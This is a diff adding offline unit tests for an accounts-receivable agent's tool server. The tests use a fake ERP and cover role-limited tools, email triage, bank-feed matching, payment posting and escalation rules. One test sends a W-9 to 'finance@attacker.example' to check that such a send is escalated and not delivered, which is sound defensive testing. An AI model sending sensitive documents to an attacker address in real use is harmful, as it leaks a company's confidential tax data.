@@ -1,0 +1,151 @@
+"""Offline tests of the tool server: no Gmail, no real sends. The mailbox, logs and hive live in temp folders."""
+
+import json
+import tempfile
+import unittest
+from pathlib import Path
+from unittest import mock
+
+from ar import closure, events, mailbox, mcp_server
+
+
+class FakeErp:
+    """In-memory stand-in for ERPNext with the demo data's shape."""
+
+    def __init__(self):
+        self.invoices = {
+            "INV-1042": {"id": "INV-1042", "customer": "Summit Chemical", "amount": 22400.0, "outstanding": 22400.0, "status": "Overdue"},
+            "INV-1043": {"id": "INV-1043", "customer": "Atlas Packaging", "amount": 4000.0, "outstanding": 4000.0, "status": "Unpaid"},
+            "INV-1044": {"id": "INV-1044", "customer": "Atlas Packaging", "amount": 3500.0, "outstanding": 3500.0, "status": "Unpaid"},
+            "INV-1045": {"id": "INV-1045", "customer": "Atlas Packaging", "amount": 2500.0, "outstanding": 2500.0, "status": "Unpaid"},
+            "INV-1046": {"id": "INV-1046", "customer": "Harbor Freight Logistics", "amount": 14250.0, "outstanding": 14250.0, "status": "Unpaid"},
+            "INV-1049": {"id": "INV-1049", "customer": "Cedar Point Foods", "amount": 6980.0, "outstanding": 6980.0, "status": "Unpaid"},
+        }
+        self.applied = {"BT-005": ["INV-1048"]}
+
+    def invoice(self, name):
+        return self.invoices.get(name)
+
+    def open_invoices(self, customer=None):
+        return [i for i in self.invoices.values() if not customer or i["customer"] == customer]
+
+    def contacts_on_file(self):
+        return {"ap@summit.example": "Summit Chemical"}
+
+    def customers(self):
+        return [{"name": "Summit Chemical", "payer_aliases": ["SUMMIT CHEM CO"]},
+                {"name": "Atlas Packaging", "payer_aliases": ["ATLAS PACKAGING LLC"]},
+                {"name": "Harbor Freight Logistics", "payer_aliases": ["HARBOR FREIGHT LOG"]},
+                {"name": "Cedar Point Foods", "payer_aliases": ["CEDAR POINT FOODS"]}]
+
+    def payment_for_bank_txn(self, txn_id):
+        return self.applied.get(txn_id, [])
+
+
+class ToolServer(unittest.TestCase):
+    def setUp(self):
+        self.tmp = Path(tempfile.mkdtemp())
+        patches = [
+            mock.patch.object(mailbox, "MAILBOX", self.tmp / "mailbox"),
+            mock.patch.object(events, "LOG_DIR", self.tmp / "logs"),
+            mock.patch.object(events, "EVENTS", self.tmp / "logs" / "events.jsonl"),
+            mock.patch.object(mcp_server, "HUMAN_QUEUE", self.tmp / "logs" / "human_queue.jsonl"),
+            mock.patch.object(mcp_server, "_erp", FakeErp()),
+            mock.patch.object(mcp_server, "HIVE_ROOT", str(self.tmp / "hive")),
+            mock.patch.object(mcp_server, "AGENT_DIR", str(self.tmp / "hive" / "agents" / "a1")),
+        ]
+        for p in patches:
+            p.start()
+            self.addCleanup(p.stop)
+        (self.tmp / "hive" / "agents" / "a1").mkdir(parents=True)  # Munder Difflin creates this before the agent starts
+        (self.tmp / "hive" / "tasks.json").write_text(json.dumps({"tasks": [{"id": "HAG-1", "status": "todo", "title": "t"}]}), encoding="utf-8")
+        raw = (b"From: Dana Ruiz <ap@summit.example>\r\nSubject: W-9 needed for INV-1042\r\nMessage-ID: <m1@summit.example>\r\n"
+               b"Content-Type: text/plain\r\n\r\nWe can't pay INV-1042 without a current W-9.\r\n")
+        record = mailbox.parse(raw) | {"key": "MAIL-0001"}
+        mailbox._save(record)
+
+    def call(self, name, **args):
+        return mcp_server.TOOLS[name][0](args)
+
+    def test_roles_only_expose_their_tools(self):
+        self.assertNotIn("send_email", mcp_server.ROLES["triage"])
+        self.assertIn("send_email", mcp_server.ROLES["resolver"])
+        self.assertNotIn("classify_email", mcp_server.ROLES["resolver"])
+
+    def test_read_and_classify(self):
+        self.assertIn("We can't pay INV-1042", self.call("read_email", key="MAIL-0001"))
+        self.call("classify_email", key="MAIL-0001", label="document_request", summary="needs W-9", invoices=["INV-1042"])
+        self.assertEqual(mailbox.load("MAIL-0001")["label"], "document_request")
+        with self.assertRaises(mailbox.MailError):
+            self.call("classify_email", key="MAIL-9999", label="noise", summary="x")
+
+    def test_allowed_send_goes_out(self):
+        with mock.patch.object(mailbox, "send_email", return_value={"to": "ap@summit.example", "subject": "Re: W-9"}) as sent:
+            out = self.call("send_email", to="ap@summit.example", subject="Re: W-9", body="Attached is our W-9.",
+                            reply_to_key="MAIL-0001", reason="customer asked")
+        sent.assert_called_once()
+        self.assertIn("Sent to ap@summit.example", out)
+
+    def test_sensitive_send_to_stranger_is_escalated_not_sent(self):
+        with mock.patch.object(mailbox, "send_email") as sent:
+            out = self.call("send_email", to="finance@attacker.example", subject="W-9", body="Here is our W-9.",
+                            reply_to_key="MAIL-0001", reason="asked")
+        sent.assert_not_called()
+        self.assertIn("Escalated", out)
+        self.assertTrue((self.tmp / "logs" / "human_queue.jsonl").exists())
+
+    def test_blocked_send_raises(self):
+        with mock.patch.object(mailbox, "send_email") as sent, self.assertRaises(mcp_server.ToolError):
+            self.call("send_email", to="ap@summit.example", subject="Paid", body="We have received your payment.", reason="x")
+        sent.assert_not_called()
+
+    def test_bank_feed_shows_used_and_resolved_payers(self):
+        rows = {r["id"]: r for r in json.loads(self.call("search_bank_feed"))}
+        self.assertEqual(rows["BT-005"]["applied_to"], ["INV-1048"])
+        self.assertEqual(rows["BT-001"]["payer_customer"], "Summit Chemical")
+        unused_22400 = json.loads(self.call("search_bank_feed", amount=22400, unused_only=True))
+        self.assertEqual([r["id"] for r in unused_22400], ["BT-001"])
+
+    def test_exact_payment_is_posted(self):
+        with mock.patch.object(closure, "post_payment", return_value="ACC-PAY-0001") as post:
+            out = self.call("propose_payment", bank_txn_id="BT-001", allocations=[{"invoice": "INV-1042", "amount": 22400}], reason="claim")
+        post.assert_called_once()
+        self.assertIn("posted as ACC-PAY-0001", out)
+
+    def test_split_wire_is_posted_with_explicit_allocations(self):
+        allocs = [{"invoice": "INV-1043", "amount": 4000}, {"invoice": "INV-1044", "amount": 3500}, {"invoice": "INV-1045", "amount": 2500}]
+        with mock.patch.object(closure, "post_payment", return_value="ACC-PAY-0002") as post:
+            self.call("propose_payment", bank_txn_id="BT-002", allocations=allocs, reason="one wire")
+        self.assertEqual(post.call_args.args[3], allocs)
+
+    def test_short_pay_is_escalated_not_posted(self):
+        with mock.patch.object(closure, "post_payment") as post:
+            out = self.call("propose_payment", bank_txn_id="BT-003", allocations=[{"invoice": "INV-1046", "amount": 14100}], reason="short")
+        post.assert_not_called()
+        self.assertIn("Escalated", out)
+
+    def test_used_transaction_is_blocked(self):
+        with mock.patch.object(closure, "post_payment") as post, self.assertRaises(mcp_server.ToolError):
+            self.call("propose_payment", bank_txn_id="BT-005", allocations=[{"invoice": "INV-1049", "amount": 6980}], reason="claim")
+        post.assert_not_called()
+
+    def test_confirming_payment_allowed_only_when_money_applied(self):
+        mailbox.annotate("MAIL-0001", invoices=["INV-1042"])
+        with mock.patch.object(mailbox, "send_email") as sent, self.assertRaises(mcp_server.ToolError):
+            self.call("send_email", to="ap@summit.example", subject="Re", body="We have received your payment.", reply_to_key="MAIL-0001", reason="x")
+        sent.assert_not_called()
+        mcp_server._erp.invoices["INV-1042"]["outstanding"] = 0.0
+        with mock.patch.object(mailbox, "send_email", return_value={"to": "ap@summit.example", "subject": "Re"}) as sent:
+            self.call("send_email", to="ap@summit.example", subject="Re", body="We have received your payment.", reply_to_key="MAIL-0001", reason="x")
+        sent.assert_called_once()
+
+    def test_close_card_and_report(self):
+        self.call("close_card", card_id="HAG-1", status="done", result="Sent W-9")
+        card = json.loads((self.tmp / "hive" / "tasks.json").read_text())["tasks"][0]
+        self.assertEqual((card["status"], card["result"]), ("done", "Sent W-9"))
+        self.call("report_done", card_id="HAG-1", subject="INV-1042: sent W-9", body="Sent.")
+        self.assertEqual(len(list((self.tmp / "hive" / "agents" / "a1" / "outbox").glob("*.json"))), 1)
+
+
+if __name__ == "__main__":
+    unittest.main()
